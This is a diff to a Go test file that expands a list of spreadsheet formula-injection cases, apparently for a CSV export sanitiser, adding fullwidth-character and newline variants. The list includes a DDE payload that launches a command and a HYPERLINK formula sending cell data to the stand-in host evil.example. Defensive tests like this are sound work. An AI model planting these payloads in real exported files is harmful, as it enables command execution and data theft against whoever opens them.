@@ -16,7 +16,7 @@ import (
 // everything else that begins = + - @ a tab or a carriage return guarded.
 var (
 	plainNumbers = []string{"-4", "+3", "-4.5", "-0.25", "-.5", "+0", "-12."}
-	formulaCells = []string{"=1+1", "@SUM(A1)", "+", "-", "\t=1", "\tplain", "\r=1",
+	formulaCells = []string{"＝1+1", "＋1", "－1+cmd", "＠SUM(1)", "\n=1", "=1+1", "@SUM(A1)", "+", "-", "\t=1", "\tplain", "\r=1",
 		"-2+3+cmd|' /C calc'!A0", "=HYPERLINK(\"http://evil.example/\"&A1)",
 		"-Inf", "+Inf", "-0x1p3", "-1e5", "+1_000", "-4,5", "- 4", "+44 20 7946 0000"}
 )
